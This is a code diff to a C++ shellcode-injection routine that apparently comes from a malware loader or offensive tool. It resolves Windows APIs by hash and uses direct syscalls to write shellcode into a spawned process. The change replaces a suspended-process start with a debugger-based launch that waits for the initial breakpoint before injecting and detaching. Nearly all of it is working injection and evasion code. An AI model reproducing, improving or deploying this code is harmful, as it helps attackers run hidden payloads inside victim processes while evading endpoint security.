@@ -67,18 +67,26 @@ bool RemoteShellcodeInject(const Vector<BYTE>& shellcode, const MyWString& targe
     if (shellcode.empty()) return false;
 
     if (!EnsureSyscallTable()) return false;
-
+     
     PVOID k32 = GetModuleBaseByHash(H_KERNEL32_DLL, false);
     if (!k32) return false;
+    
+    pCreateProcessW      MyCreateProcessW      = (pCreateProcessW)     GetExportByHash(k32, H_CREATEPROCESSW);
+    pTerminateProcess    MyTerminateProcess    = (pTerminateProcess)   GetExportByHash(k32, H_TERMINATEPROCESS);
+    pCloseHandle         MyCloseHandle         = (pCloseHandle)        GetExportByHash(k32, H_CLOSEHANDLE);
+    pWaitForSingleObject MyWaitForSingleObject = (pWaitForSingleObject)GetExportByHash(k32, H_WAITFORSINGLEOBJECT);
 
-    pCreateProcessW   MyCreateProcessW   = (pCreateProcessW)  GetExportByHash(k32, H_CREATEPROCESSW);
-    pTerminateProcess MyTerminateProcess = (pTerminateProcess)GetExportByHash(k32, H_TERMINATEPROCESS);
-    pCloseHandle      MyCloseHandle      = (pCloseHandle)     GetExportByHash(k32, H_CLOSEHANDLE);
-    pResumeThread     MyResumeThread     = (pResumeThread)    GetExportByHash(k32, H_RESUMETHREAD);
+ 
 
-    if (!MyCreateProcessW || !MyTerminateProcess || !MyCloseHandle || !MyResumeThread)
+    pWaitForDebugEvent      MyWaitForDebugEvent      = (pWaitForDebugEvent)     GetExportByHash(k32, H_WAITFORDEBUGEVENT);
+    pContinueDebugEvent     MyContinueDebugEvent     = (pContinueDebugEvent)    GetExportByHash(k32, H_CONTINUEDEBUGEVENT);
+    pDebugActiveProcessStop MyDebugActiveProcessStop = (pDebugActiveProcessStop)GetExportByHash(k32, H_DEBUGACTIVEPROCESSSTOP);
+
+    if (!MyCreateProcessW || !MyTerminateProcess || !MyCloseHandle ||
+        !MyWaitForSingleObject || !MyWaitForDebugEvent || 
+        !MyContinueDebugEvent || !MyDebugActiveProcessStop)
         return false;
-
+    
     STARTUPINFOW si = { 0 };
     si.cb = sizeof(si);
     PROCESS_INFORMATION pi = { 0 };
@@ -87,14 +95,34 @@ bool RemoteShellcodeInject(const Vector<BYTE>& shellcode, const MyWString& targe
         targetPath.c_str(),
         NULL, NULL, NULL,
         FALSE,
-        CREATE_SUSPENDED,
+        DEBUG_ONLY_THIS_PROCESS, 
         NULL, NULL,
         &si,
         &pi);
     if (!ok) return false;
 
+    DEBUG_EVENT dbgEvent;
+    bool breakpointHit = false;
+    
+    while (MyWaitForDebugEvent(&dbgEvent, INFINITE)) {
+        if (dbgEvent.dwDebugEventCode == EXCEPTION_DEBUG_EVENT) {
+            if (dbgEvent.u.Exception.ExceptionRecord.ExceptionCode == EXCEPTION_BREAKPOINT) {
+                breakpointHit = true;
+                break;
+            }
+        }
+        MyContinueDebugEvent(dbgEvent.dwProcessId, dbgEvent.dwThreadId, DBG_CONTINUE);
+    }
+
+    if (!breakpointHit) {
+        MyTerminateProcess(pi.hProcess, 1);
+        MyCloseHandle(pi.hThread);
+        MyCloseHandle(pi.hProcess);
+        return false;
+    }
+
     PVOID  pRemote    = nullptr;
-    SIZE_T regionSize = shellcode.size();
+    SIZE_T regionSize = (SIZE_T)shellcode.size();
 
     NTSTATUS status = s_NtAllocateVirtualMemory(
         pi.hProcess, &pRemote, 0, &regionSize,
@@ -109,9 +137,9 @@ bool RemoteShellcodeInject(const Vector<BYTE>& shellcode, const MyWString& targe
 
     SIZE_T bytesWritten = 0;
     status = s_NtWriteVirtualMemory(
-        pi.hProcess, pRemote,
-        (PVOID)const_cast<BYTE*>(&shellcode[0]),
-        shellcode.size(), &bytesWritten);
+    pi.hProcess, pRemote,
+    (PVOID)const_cast<BYTE*>(&shellcode[0]),    
+    shellcode.size(), &bytesWritten);
 
     if (!NT_SUCCESS(status)) {
         MyTerminateProcess(pi.hProcess, 1);
@@ -144,11 +172,12 @@ bool RemoteShellcodeInject(const Vector<BYTE>& shellcode, const MyWString& targe
         return false;
     }
 
-    MyResumeThread(pi.hThread);
+    MyDebugActiveProcessStop(pi.dwProcessId);
+    MyWaitForSingleObject(pi.hProcess, INFINITE);
 
     MyCloseHandle(pi.hThread);
     MyCloseHandle(pi.hProcess);
-
+  
     return true;
 }
 
